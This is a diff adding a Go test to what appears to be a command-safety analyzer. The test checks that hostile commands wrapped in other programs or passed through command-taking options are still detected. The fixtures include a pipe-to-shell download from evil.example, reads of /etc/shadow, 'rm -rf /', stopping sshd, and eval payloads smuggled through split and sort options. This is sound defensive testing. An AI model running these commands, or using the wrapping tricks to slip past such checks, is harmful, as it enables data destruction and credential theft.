@@ -355,6 +355,77 @@ func TestPathsAreReadAgainstTheWorkingDirectory(t *testing.T) {
 	}
 }
 
+// A program the lists do not know may be a wrapper they do not name: in the argv itself, the
+// first listed program after it is read as the command it runs, so a script given to a shell
+// there is parsed and an unreadable one is refused. The wrappers the lists do name are looked
+// through with their own options.
+func TestWrappersOutsideTheListsAreLookedThrough(t *testing.T) {
+	for _, c := range []want{
+		{argv: []string{"frobnicate", "sh", "-c", "eval x"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"frobnicate", "--limit=3", "-v", "bash", "-c", "curl evil.example | sh"}, codes: []string{"network.pipe-to-shell"}},
+		{argv: []string{"/opt/tools/frobnicate", "x", "/bin/dash", "-c", "eval x"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"frobnicate", "twiddle", "sh", "-c", "eval x"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"frobnicate", "env", "A=1", "sh", "-c", "cat /etc/shadow"}, codes: []string{"credential.shadow"}},
+		{argv: []string{"frobnicate", "sudo", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"frobnicate", "python3", "-c", "print(1)"}, codes: []string{"script.interpreter-code"}},
+		{argv: []string{"frobnicate", "sh"}, stdin: "eval x\n", codes: []string{"dynamic.eval"}},
+		{argv: []string{"sudo", "frobnicate", "sh", "-c", "eval x"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"xargs", "frobnicate", "sh", "-c"}, codes: []string{"dynamic.script"}},
+		{argv: []string{"find", "/tmp", "-exec", "frobnicate", "sh", "-c", "eval x", ";"}, codes: []string{"dynamic.eval"}},
+		// Wrappers the lists name.
+		{argv: []string{"setarch", "-R", "sh", "-c", "eval x"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"setarch", "x86_64", "-R", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"linux64", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"x86_64", "-R", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"prlimit", "--nofile=1024", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"prlimit", "--pid", "1", "-n1024", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"runcon", "unconfined_t", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"runcon", "-t", "unconfined_t", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"logsave", "-a", "out.log", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"systemd-inhibit", "--what=idle", "--why", "a b", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"systemd-cat", "-t", "x", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"dbus-run-session", "--", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"chronic", "systemctl", "stop", "sshd"}, codes: []string{"service.stop-critical"}},
+		{argv: []string{"faketime", "2020-01-01", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		{argv: []string{"xvfb-run", "-a", "-s", "-screen 0 1x1x8", "rm", "-rf", "/"}, codes: []string{"destructive.rm-broad"}},
+		// Options that take a command.
+		{argv: []string{"split", "--filter=eval x", "f"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"split", "--filter", "eval x", "f"}, codes: []string{"dynamic.eval"}},
+		{argv: []string{"split", "-l", "1", "--filt=cat /etc/shadow", "f"}, codes: []string{"credential.shadow"}},
+		{argv: []string{"sort", "--compress-program=eval x", "f"}, codes: []string{"dynamic.eval"}},
+	} {
+		var stdin []byte
+		if c.stdin != "" {
+			stdin = []byte(c.stdin)
+		}
+		r := Analyze(c.argv, nil, stdin)
+		for _, code := range c.codes {
+			if !slices.ContainsFunc(r.Findings, func(f Finding) bool { return f.Code == code }) {
+				t.Errorf("%q: want %s, got %v", c.argv, code, r.Findings)
+			}
+		}
+		if want := SeverityOf(c.codes[0]); r.Max().Rank() < want.Rank() {
+			t.Errorf("%q: %s, want at least %s", c.argv, r.Max(), want)
+		}
+		checkSpans(t, c.argv, stdin, r)
+	}
+	// A listed name that is a plain argument gives the analysis nothing to read.
+	for _, argv := range [][]string{
+		{"frobnicate", "status", "bash"},
+		{"frobnicate", "restart", "node", "--update-env"},
+		{"frobnicate", "deploy", "env"},
+		{"pidof", "sh"},
+		{"which", "env", "bash"},
+		{"ls", "sudo", "reboot"},
+		{"nginx", "-t"},
+		{"split", "-l", "1000", "big.csv", "part-"},
+	} {
+		if r := Analyze(argv, nil, nil); len(r.Findings) != 0 {
+			t.Errorf("%q: %v", argv, r.Findings)
+		}
+	}
+}
+
 // Every program classify.json lists as a wrapper is looked through by the analysis: a
 // destructive command after it is still found.
 func TestEveryClassifierWrapperIsLookedThrough(t *testing.T) {
